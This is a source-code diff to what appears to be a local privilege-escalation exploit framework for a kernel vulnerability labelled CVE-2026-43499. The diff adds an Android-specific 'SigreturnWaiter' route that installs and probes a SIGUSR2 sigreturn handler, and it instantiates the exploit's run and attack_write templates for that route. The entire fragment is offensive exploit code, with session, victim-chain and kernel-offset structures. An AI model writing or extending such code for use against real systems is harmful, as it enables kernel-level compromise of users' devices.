@@ -432,6 +432,25 @@ namespace lsprivilege::session::backend {
         signal(SIGPIPE, SIG_IGN);
         kernel::set_limit();
         route::reserve_standard_io();
+#if defined(__ANDROID__)
+        if (session.profile.route() == profile::RouteKind::SigreturnWaiter) {
+            const bool handler_installed = route::install_sigreturn_handler();
+            pr_info("sigreturn handler setup route=%u loaded=%d install=%d\n",
+                    static_cast<unsigned>(session.profile.route()),
+                    session.profile.loaded() ? 1 : 0, handler_installed ? 1 : 0);
+            if (!handler_installed) {
+                pr_error("sigreturn SIGUSR2 handler install failed\n");
+                return StageResult::Failed;
+            }
+            pr_info("sigreturn probe start\n");
+            const bool probe_ok = route::probe_sigreturn_handler();
+            pr_info("sigreturn probe self=%d\n", probe_ok ? 1 : 0);
+            if (!probe_ok) {
+                pr_error("sigreturn SIGUSR2 delivery probe failed\n");
+                return StageResult::Failed;
+            }
+        }
+#endif
         if (config::runtime_config_snapshot().init() != 0) {
             pr_error("runtime configuration failed errno=%d\n", errno);
             throw FatalError{};
@@ -560,5 +579,9 @@ namespace lsprivilege::session::backend {
     template Status Cve2026_43499Policy::attack_write<route::TcpPolicy>(
         ExploitSession &, const memory::WriteRequest &, const char *);
     template Status Cve2026_43499Policy::attack_write<route::MulticastPolicy>(
+        ExploitSession &, const memory::WriteRequest &, const char *);
+    template StageResult Cve2026_43499Policy::run<route::SigreturnWaiterPolicy>(
+        ExploitSession &, const profile::kernel_offsets &, const char *, bool, VictimChain &);
+    template Status Cve2026_43499Policy::attack_write<route::SigreturnWaiterPolicy>(
         ExploitSession &, const memory::WriteRequest &, const char *);
 } // namespace lsprivilege::session::backend
